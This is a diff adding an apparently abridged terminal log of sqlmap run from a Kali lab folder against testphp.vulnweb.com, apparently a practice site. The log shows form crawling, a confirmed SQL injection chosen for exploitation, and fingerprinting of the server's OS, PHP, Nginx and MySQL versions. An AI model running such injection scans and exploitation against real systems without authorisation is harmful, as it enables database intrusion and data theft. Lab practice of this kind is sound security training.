@@ -1,0 +1,28 @@
+┌──(kali㉿kali)-[~/Desktop/lab]
+└─$ sudo sqlmap -u http://testphp.vulnweb.com/ --forms --crawl=2
+[*] starting @ 00:43:09 /2026-01-12/
+do you want to check for the existence of site's sitemap(.xml) [y/N] y
+[00:43:14] [WARNING] 'sitemap.xml' not found
+[00:43:14] [INFO] starting crawler for target URL 'http://testphp.vulnweb.com/'
+[00:43:14] [INFO] searching for links with depth 1
+[00:43:14] [INFO] searching for links with depth 2
+please enter number of threads? [Enter for 1 (current)] 1
+[00:43:23] [WARNING] running in a single-thread mode. This could take a while
+do you want to normalize crawling results [Y/n] y
+do you want to store crawling results to a temporary file for eventual further processing
+with other tools [y/N] y
+[00:43:36] [INFO] writing crawling results to a temporary file
+'/tmp/sqlmaprca8fit_251229/sqlmapcrawler-jh78886s.csv'
+do you want to exploit this SQL injection? [Y/n] y
+[00:50:39] [INFO] the back-end DBMS is MySQL
+[00:50:39] [CRITICAL] unable to connect to the target URL. sqlmap is going to retry the
+request(s)
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+SQL injection vulnerability has already been detected against 'testphp.vulnweb.com'. Do
+you want to skip further tests involving it? [Y/n] y
+[00:50:52] [INFO] skipping 'http://testphp.vulnweb.com/hpp/?pp=12'
+[00:50:52] [INFO] you can find results of scanning in multiple targets mode inside the
+CSV file '/root/.local/share/sqlmap/output/results-01122026_1243am.csv'
+[*] ending @ 00:50:52 /2026-01-12/ 
